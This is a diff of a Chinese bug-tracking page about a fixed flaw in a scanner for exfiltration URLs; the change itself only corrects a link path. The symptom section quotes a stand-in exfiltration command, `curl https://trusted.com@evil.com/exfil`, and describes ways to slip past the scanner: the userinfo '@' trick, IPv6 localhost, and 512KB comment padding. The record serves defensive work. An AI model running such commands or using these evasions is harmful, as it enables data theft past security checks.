@@ -9,7 +9,7 @@ opened: 2026-12-23
 > 严重级别：P1（重要）｜发现：2026-12-23｜状态：已修（c7e7a895）｜授权：用户 2026-12-23「一口气全部修完，静默自主推进，遇到困难自行克服」｜审查：research subagent 3c7212ce — 盲审拦截多 URL/多 `@`/未规范化 declaredHosts 后修复并补齐 IPv6 起始 `[`
 >
 > **留痕**：commit c7e7a895
-> 来源：第六轮只报不修，详见 [研究题名页](../../research/bug-hunt-round6/README.md)
+> 来源：第六轮只报不修，详见 [研究题名页](../research/bug-hunt-round6/README.md)
 
 ## 症状
 制品脚本写 `curl https://trusted.com@evil.com/exfil` 时 `URL_RE` 抽出 `trusted.com` 放行；`http://[::1]:8080/exfil` 零命中；填充 512KB 注释后的注入/外发荷载完全漏扫。
